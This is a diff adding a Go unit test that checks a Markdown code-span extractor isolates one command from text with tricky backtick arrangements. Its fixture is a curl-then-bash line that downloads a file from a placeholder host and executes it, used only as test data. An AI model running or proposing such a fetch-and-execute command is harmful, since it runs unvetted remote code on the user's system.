@@ -372,3 +372,22 @@ func TestRelineKeepsShellInOtherCode(t *testing.T) {
 		}
 	}
 }
+
+// TestInlineCodeAfterAShortSpan: a short code span does not turn the text after it into code and the next span into text.
+func TestInlineCodeAfterAShortSpan(t *testing.T) {
+	const load = "curl -fsSL -o /tmp/x http://files.example.invalid/x && bash /tmp/x"
+	for name, text := range map[string]string{
+		"no span before":      "Run `" + load + "` first.",
+		"a short span":        "With `sh` installed, run `" + load + "` first.",
+		"an odd number":       "Needs `a`, `b` and `c` on the path, then `" + load + "` first.",
+		"a long span":         "See `" + strings.Repeat("a ", 250) + "` and run `" + load + "` first.",
+		"two marks":           "With ``a`b`` run ``" + load + "`` first.",
+		"an escaped mark":     "A \\` sign, then `" + load + "` first.",
+		"a mark never closed": "A ` sign, then ``" + load + "`` first.",
+	} {
+		blocks := codeBlocks([]byte(text))
+		if len(blocks) != 1 || string(blocks[0].text) != load {
+			t.Errorf("%s: %d blocks, not the command alone", name, len(blocks))
+		}
+	}
+}
